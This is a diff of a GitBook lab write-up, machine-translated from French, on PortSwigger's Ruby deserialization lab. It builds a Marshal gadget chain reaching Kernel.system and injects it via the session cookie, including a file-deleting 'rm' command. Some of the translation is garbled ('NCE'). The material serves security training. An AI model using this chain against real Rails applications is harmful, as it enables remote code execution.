@@ -1,32 +1,51 @@
 ---
+description: >-
+  Ruby Deserialization with Document Gadget notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: box-open
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Ruby Deserialization with Document Gadget
 
-# Désérialisation Ruby avec gadget documenté
-
-### Exploiting Ruby deserialization using a documented gadget chain
+### Exploiting Ruby Deserialization Using a Documented Gadget Chain
 
 {% embed url="https://portswigger.net/web-security/deserialization/exploiting/lab-deserialization-exploiting-ruby-deserialization-using-a-documented-gadget-chain" %}
 
-**Contexte du laboratoire**
+**Lab Background**
 
-Ce laboratoire utilise un mécanisme de session basé sur la sérialisation et repose sur le framework **Ruby on Rails**.\
-Il existe des chaînes de gadgets **publiquement documentées** permettant d’obtenir une **exécution de code à distance (RCE)** via `Marshal`.
+This lab uses a session mechanism based on serialization and is based on the **Ruby on Rails** framework. \
+There are publicly documented** gadgets that allow a ** remote code execution (NCE)** via `Marshal`.
 
-Objectif :\
-Créer un objet sérialisé malveillant, l’injecter dans le cookie de session et supprimer le fichier :
+Objective:\
+Create a malicious serialized object, inject into the session cookie and delete the file:
 
 ```bash
 /home/carlos/morale.txt
 ```
 
-Identifiants fournis :
+Identifier provided:
 
 wiener : peter
 
-**Analyse de la session**
+**Analysis of the session**
 
-Après authentification, le serveur fournit un cookie de session sérialisé en Base64 :
+After authentication, the server provides a serialized session cookie in Base64:
 
 {% code overflow="wrap" %}
 ```bash
@@ -34,11 +53,11 @@ BAhvOglVc2VyBzoOQHVzZXJuYW1lSSILd2llbmVyBjoGRUY6EkBhY2Nlc3NfdG9rZW5JIiV6YmI1YWVj
 ```
 {% endcode %}
 
-Cela indique clairement l’utilisation de `Marshal.dump` côté serveur.
+This clearly indicates the use of `Marshal.dump` on the server side.
 
 {% embed url="https://devcraft.io/2021/01/07/universal-deserialisation-gadget-for-ruby-2-x-3-x.html" %}
 
-Une chaîne de gadgets documentée basée sur les classes Ruby suivantes est utilisée :
+A documented gadgets string based on the following Ruby classes is used:
 
 * `Gem::SpecFetcher`
 * `Gem::Installer`
@@ -47,11 +66,11 @@ Une chaîne de gadgets documentée basée sur les classes Ruby suivantes est uti
 * `Net::WriteAdapter`
 * `Gem::Package::TarReader`
 
-Cette chaîne permet de déclencher un appel à `Kernel.system`.
+This string triggers a call to `Kernel.system`.
 
 **Construction du payload Ruby**
 
-Le code suivant permet de créer un objet sérialisé exécutant la commande ciblée :
+The following code is used to create a serialized object running the target command:
 
 ```ruby
 # Autoload the required classes
@@ -97,17 +116,24 @@ puts payload
 {% embed url="https://playground.masteringbackend.com/ruby" %}
 
 ```ruby
-[cGem::SpecFetchercGem::InstallerU:Gem::Requirement[o:Gem::Package::TarReader:@ioo:Net::BufferedIO;o:#Gem::Package::TarReader::Entry:
-@readi:@headerI"aaa:ET:@debug_outputo:Net::WriteAdapter:@socketo:Gem::RequestSet:
-@setso;;mKernel:@method_id:system:
-@git_setI"rm /home/carlos/morale.txt;T;:resolve
+[cGem::SpecFetchercGem::InstallerU:Gem::Requirement[o:
+Gem::Package::TarReader:@ioo:Net::BufferedIO;o:#Gem::Package::TarReader::Entry:
+@readi:
+@headerI"aaa:ET:@debug_outputo:Net::WriteAdapter:
+@socketo:Gem::RequestSet:
+@setso;;m
+Kernel:@method_id:
+system:
+@git_setI"rm /home/carlos/morale.txt;
+T;:
+resolve
 ```
 
 <figure><img src="../../.gitbook/assets/{521CCAD3-2CAC-4E01-B1CD-107268C319DA}.png" alt=""><figcaption></figcaption></figure>
 
 **Encodage en Base64**
 
-Pour pouvoir injecter le payload dans le cookie de session, il est encodé en Base64 :
+In order to inject payload into the session cookie, it is encoded in Base64:
 
 ```java
 puts Base64.encode64(payload)
